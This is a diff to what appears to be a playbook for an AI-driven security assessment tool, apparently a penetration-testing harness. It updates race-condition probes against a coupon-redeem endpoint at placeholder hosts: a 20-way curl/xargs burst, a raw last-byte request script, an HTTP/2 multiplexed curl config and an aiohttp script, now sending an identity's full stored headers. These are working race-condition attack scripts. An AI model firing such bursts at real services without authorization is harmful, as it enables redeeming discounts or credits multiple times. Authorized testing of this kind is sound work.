@@ -71,10 +71,19 @@ runtime command, never as backgrounded host-side curls:
 ```bash
 vigil assess kali exec --technique RACE-CONDITION --probe-kind payload --identity-env A=user_a \
   --intent "20-way redeem burst (wide window)" --phase consume-test --timeout 120 -- bash -c '
+h=$(mktemp); trap "rm -f $h" EXIT   # a file of its own: lanes share the runtime
+printf "%s\n" "$VIGIL_HEADERS_A" > "$h"   # every header the identity holds
 seq 1 20 | xargs -P 20 -I{} curl -s -o /dev/null -w "%{http_code}\n" -X POST \
-  -b "$VIGIL_COOKIE_A" -H "Content-Type: application/json" \
+  -H @"$h" -H "Content-Type: application/json" \
   -d "{\"code\":\"COUPON\"}" https://target.example/api/redeem | sort | uniq -c'
 ```
+
+Write the headers to a `mktemp` file, never a fixed path: parallel lanes share the runtime
+container, and another lane's identity written to the same file sends this burst as the wrong user.
+
+Send `$VIGIL_HEADERS_A` whole, never only `$VIGIL_COOKIE_A`: the cookie projection drops the
+identity's CSRF token and other stored headers, so a state-changing request is refused for that
+reason and reads as an authorization denial.
 
 A curl/xargs burst spreads requests over milliseconds; it finds wide windows only. A negative from
 it is not conclusive: run the last-byte script below before closing the lead, and record
@@ -92,7 +101,7 @@ HOST, PATH, N = "target.example", "/api/redeem", 20
 body = b'{"code":"COUPON"}'
 extra = os.environ.get("VIGIL_REQUIRED_HEADERS", "")  # program attribution headers, when declared
 head = (f"POST {PATH} HTTP/1.1\r\nHost: {HOST}\r\n"
-        f"Cookie: {os.environ['VIGIL_COOKIE_A']}\r\n"
+        + "".join(f"{line}\r\n" for line in os.environ["VIGIL_HEADERS_A"].splitlines())
         + "".join(f"{line}\r\n" for line in extra.splitlines() if line)
         + f"Content-Type: application/json\r\nContent-Length: {len(body)}\r\n"
         "Connection: close\r\n\r\n")
@@ -113,27 +122,30 @@ Prepare N identical requests via curl config file (runtime curl, HTTP/2 multiple
 ```bash
 vigil assess kali exec --technique RACE-CONDITION --probe-kind payload --identity-env A=user_a \
   --intent "20-way HTTP/2 multiplexed redeem burst" --phase consume-test --timeout 120 -- bash -c '
+h=$(mktemp); cfg=$(mktemp); trap "rm -f $h $cfg" EXIT
+printf "%s\n" "$VIGIL_HEADERS_A" > "$h"
 # Create config file with 20 parallel POST requests
 for i in $(seq 1 20); do
   echo "url = https://target/redeem-coupon"
   echo "request = POST"
   echo "data = code=DISCOUNT50"
-  echo "cookie = \"$VIGIL_COOKIE_A\""
+  echo "header = \"@$h\""
   echo "next"
-done > /tmp/race_config.txt
+done > "$cfg"
 
 # Send all simultaneously via HTTP/2 multiplexing
-curl --parallel --parallel-max 20 -K /tmp/race_config.txt -o /dev/null -w "%{http_code}\n"'
+curl --parallel --parallel-max 20 -K "$cfg" -o /dev/null -w "%{http_code}\n"'
 ```
 
 Alternative: Python asyncio for precise timing (the runtime's `python3` has `aiohttp`; run it as a
-probe script through `vigil assess kali exec … -- python3 <script>`,
+probe script through `vigil assess kali exec … --identity-env A=user_a -- python3 <script>`,
 `agent/skills/write-probe-script/SKILL.md`):
 
 ```python
-import asyncio, aiohttp
+import asyncio, aiohttp, os
+headers = dict(line.split(": ", 1) for line in os.environ["VIGIL_HEADERS_A"].splitlines())
 async def race():
-    async with aiohttp.ClientSession() as s:
+    async with aiohttp.ClientSession(headers=headers) as s:
         tasks = [s.post('https://target/redeem-coupon', data={'code':'DISCOUNT50'}) for _ in range(20)]
         return await asyncio.gather(*tasks)
 asyncio.run(race())
